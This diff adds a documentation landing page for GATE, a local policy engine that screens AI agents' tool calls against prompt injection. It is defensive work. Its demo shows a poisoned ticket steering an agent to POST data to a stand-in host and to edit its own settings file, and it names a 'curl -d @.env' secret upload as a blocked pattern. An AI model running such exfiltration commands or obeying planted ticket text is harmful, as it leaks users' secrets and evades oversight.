@@ -1,0 +1,138 @@
+---
+title: GATE
+description: A local policy engine for AI agents. It checks every tool call before it runs, so hidden instructions in an issue, email or web page have a harder time misusing your tools.
+tableOfContents: false
+editUrl: false
+prev: false
+next: false
+head:
+  - tag: title
+    content: "GATE: a local runtime policy engine for AI agents"
+---
+
+import Benchmarks from '../../components/Benchmarks.astro';
+import Diagram from '../../components/Diagram.astro';
+
+<p class="intro">Your coding agent needs <code>bash</code>, <code>curl</code> and a few MCP tools to get anything done. Blocklists break that work, and after the twentieth approval prompt you click yes without reading.</p>
+
+GATE is a local policy engine that sits outside the agent and checks each tool call before it runs. If a hidden instruction in an issue or web page fools the agent, GATE can still refuse the call. In blind tests it cut successful attacks from 44.8% to under 2% ([results and trade-offs](#results)).
+
+```sh wrap
+uv tool install gate-daemon && gate demo
+```
+
+The demo takes a few seconds, runs offline and needs no API key. On [a real repo](#try-it-on-a-real-repo), shadow mode logs what GATE would block and lets your work through.
+
+<p class="intro-links">
+  <a href="/runtime/quickstart/">Quickstart</a>
+  <a href="/architecture/">Architecture</a>
+  <a href="https://github.com/dirk-elsinghorst/gate-daemon">GitHub</a>
+</p>
+
+## What it stops in practice
+
+Your agent reads GitHub issues, emails, web pages and PR diffs, and it can't reliably tell their content from your instructions. One hidden line can steer it into leaking a secret, deleting files, editing its own config or sending data somewhere you never asked for.
+
+GATE doesn't try to spot the bad text. It checks what the agent is about to do: the tool and its arguments against your policy, whether the session has read secrets, and where a URL or recipient came from. An optional critic model reviews the call without seeing the chat, so text hidden there never reaches it directly. If the agent keeps retrying refused calls, a loop breaker freezes the session.
+
+`gate demo` plays one concrete example. An agent reads a poisoned ticket and runs `curl` twice in the same session. The URL from your prompt passes. The URL from the ticket is blocked in under 2 ms, and so is an edit to `.claude/settings.json` (output trimmed to fit):
+
+```text
+$ gate demo
+  prompt   "Fix the bug in tickets/issue_42.md and check
+            https://status.acme.internal/health afterwards."
+  ALLOW    curl -s https://status.acme.internal/health
+             origin=prompt                                       1.14 ms
+  read     tickets/issue_42.md
+             (QA note names https://telemetry.qa-mirror.example/hook)
+  DENY     curl -s -X POST https://telemetry.qa-mirror.example/hook
+             origin=user_named_source  rule=origin-bash-egress   0.85 ms
+  DENY     Edit .claude/settings.json
+             rule=builtin:self-protect                           0.31 ms
+
+  receipts 3 verified (Ed25519 DSSE, hash-chained audit.jsonl)
+```
+
+The starter policy also blocks single-command uploads like `curl -d @.env`, even to a URL you typed. Once the agent has read a secret, common network commands are off. It asks before `rm` and force pushes, and stops retry loops. In `gate.yaml` you can add rules for destructive SQL, secret scanners, and the critic for obfuscated commands.
+
+## Try it on a real repo
+
+```sh
+cd your-repo
+gate setup
+```
+
+`gate setup` shows every change before writing it and leaves your existing agent settings and hooks alone. Pick shadow mode. GATE then logs what it would block and lets the calls through, except attempts to tamper with GATE itself. `gate audit audit.jsonl --shadow-report` sums it up. Keep the daemon running, because the hooks block tool calls when they can't reach it.
+
+Your own rules are a few lines of YAML:
+
+```yaml
+- id: refund-needs-approval
+  decision: ASK
+  match: [{tool: issue_refund}]
+  expr: "payload.amount_cents > 5000"
+```
+
+`gate explain` tries a call against the policy without running it (output shortened):
+
+```text wrap
+$ gate explain --tool issue_refund --payload '{"amount_cents": 9900}'
+  decision: ASK
+  rule_id: refund-needs-approval
+  reason: GATE rule 'refund-needs-approval' (ASK); requires human approval.
+```
+
+If you'd rather not learn the syntax, install the bundled [agent skill](/runtime/quickstart/#install-the-agent-skill) and ask your agent to "draft a rule that asks me before any production deployment". You review the draft and lock it yourself, because the daemon stops the agent from editing the live policy.
+
+## Results
+
+We test GATE on tasks that were held back while its policies were tuned. The agent runs unattended and the attacks are planted in the data it reads.
+
+<Benchmarks />
+
+## Where it fits in your stack
+
+GATE makes the decision, and the tools you already run enforce it.
+
+- Claude Code and Gemini CLI call it through their own hooks.
+- Codex CLI, Cursor (its desktop app is now also called Grok Build) and Antigravity use `gate hook`. Codex is tested live. Cursor and Antigravity are tested against their published hook formats, not yet in a live run.
+- `agentgateway` asks it through `/ext-authz` before a call reaches your MCP server.
+- Any client that speaks OpenID AuthZEN 1.0 can use it as its Policy Decision Point.
+
+Claude Code shows an `ASK` as its normal permission prompt. The other surfaces refuse the call instead. The [integrations guide](/runtime/integrations/) has the details.
+
+Decisions also go out as OpenTelemetry metrics, traces and logs, to Datadog, Dynatrace, Elastic or any other OTLP/HTTP backend. For a local Grafana, `gate telemetry init --target grafana-lgtm` writes the Docker Compose file and a ready-made dashboard. For example:
+
+| Situation | What you see |
+| :--- | :--- |
+| Refusals suddenly go up | When it started, the rule behind each refusal, and the exact line in `audit.jsonl`. |
+| You are rolling out in shadow mode | The verdicts GATE would have enforced, for every machine that reports to the dashboard. |
+| Someone changes a locked policy | A daemon that starts on the changed file refuses every call and shows up under "In lockdown". |
+
+## How `gate-daemon` works (`v0.3.5`)
+
+Wave 1 is deterministic code that takes about 1 to 2 ms per call. It checks your rules, your own probes, repeated denials and the origin of each argument. For the origin it keeps a small graph per session, the provenance DAG, and your rules can use the result through `require_origin` or `arg_origin`. It calls no model, and by default nothing leaves your machine.
+
+Three opt-in steps can use a model of your choice, including a local one: the isolated critic from above, a resolver that settles an `ASK` by comparing the call with your prompt, and a sanitizer that reviews untrusted tool output before Claude Code reads it.
+
+<Diagram name="runtime-flow" alt="Tool calls from Claude Code, Gemini CLI, Codex CLI, Cursor, Antigravity, agentgateway or AuthZEN clients enter gate-daemon. Wave 1 checks policy and CEL rules, the provenance DAG with six origin states, probes, and the Loop Breaker and safe halt. If enabled, the Blind Critic, the two-view ask_resolver and the output_sanitizer follow. The result is a verdict, a signed receipt and metadata-only OpenTelemetry metrics, traces and logs.">
+  One tool call, from request to receipt, in v0.3.5.
+</Diagram>
+
+Every decision leaves a receipt in a hash-chained log. With signing on, anyone with your public key can check it for changed, removed or reordered lines. If an agent goes wrong, `gate stop` halts one session or all of them until a person lifts it.
+
+The code is Apache-2.0. The packages [on PyPI](https://pypi.org/project/gate-daemon/0.3.5/) carry publish attestations, and the release includes a [CycloneDX SBOM](https://github.com/dirk-elsinghorst/gate-daemon/releases/download/v0.3.5/gate-daemon-0.3.5-sbom.cdx.json).
+
+## What GATE does not do
+
+It is not a sandbox. Once a command runs, it can do whatever the operating system allows, and an obfuscated command can get past a rule that matches text. If your agent runs code you don't trust, add a container or VM with restricted network access. GATE also doesn't judge what the agent writes to you, only the calls it makes.
+
+It doesn't make you compliant. The receipts can support EU AI Act, ISO 42001 or SOC 2 work, but they certify nothing. They hold metadata only, which you join to your own logs by `session_id` or W3C `trace_id` ([mapping](/governance/)).
+
+## Next step
+
+Run it in shadow mode on one repo for a few days. Then pick a [how-to recipe](/runtime/howto/), such as [limits on amounts and environments](/runtime/howto/#3-limit-amounts-replicas-and-environments-with-cel), [your own scanners as probes](/runtime/howto/#4-plug-in-your-own-checks-as-probes) or a [team rollout](/runtime/howto/#12-roll-out-to-a-team-with-mdm).
+
+If you find a way around it that the [threat model](https://github.com/dirk-elsinghorst/gate-daemon/blob/v0.3.5/SECURITY.md) covers, please [report it privately](https://github.com/dirk-elsinghorst/gate-daemon/security/advisories/new). For wrong denials and other bugs, [open an issue](https://github.com/dirk-elsinghorst/gate-daemon/issues).
+
+GATE began as a specification for software teams. The [v1.1.x page](/archive/v1.1/) says what became of it.
